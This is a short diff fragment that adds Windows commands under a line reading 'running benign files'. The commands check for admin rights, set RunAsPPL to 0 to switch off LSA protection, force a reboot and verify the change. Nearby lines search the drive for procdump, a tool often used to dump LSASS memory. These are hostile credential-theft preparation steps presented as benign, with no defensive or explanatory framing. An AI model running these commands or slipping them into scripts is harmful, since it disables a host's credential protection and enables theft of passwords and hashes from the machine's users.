@@ -1,4 +1,8 @@
 running benign files 
+([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 0 /f
+shutdown /r /t 0
+reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL
 Get-ChildItem -Path C:\ -Filter procdump*.exe -Recurse -ErrorAction SilentlyContinue | Select-Object FullName
 
 $dir = "C:\Temp\Sysinternals"
